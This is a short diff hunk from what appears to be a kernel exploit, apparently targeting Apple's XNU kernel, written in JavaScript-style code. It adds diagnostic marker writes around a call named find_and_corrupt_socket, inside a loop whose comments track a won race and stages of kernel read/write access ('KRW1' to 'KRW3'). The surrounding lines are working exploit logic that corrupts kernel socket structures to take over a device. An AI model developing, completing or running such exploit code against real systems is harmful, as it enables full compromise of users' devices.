@@ -1433,7 +1433,10 @@
           uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n)); // "KRW1+offset"
           if (kr == KERN_SUCCESS) {
             uwrite64(_marker_surface + 0x3F08n, 0x4b52573200000000n); // "KRW2" — race success
-            if (find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false) == KERN_SUCCESS) {
+            let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
+            uwrite64(_marker_surface + 0x3F08n, 0x4b52573300000000n); // "KRW3" — after find_and_corrupt
+            uwrite64(_marker_surface + 0x3F68n, fac_result); // diag: result
+            if (fac_result == KERN_SUCCESS) {
               success = true;
               break;
             }
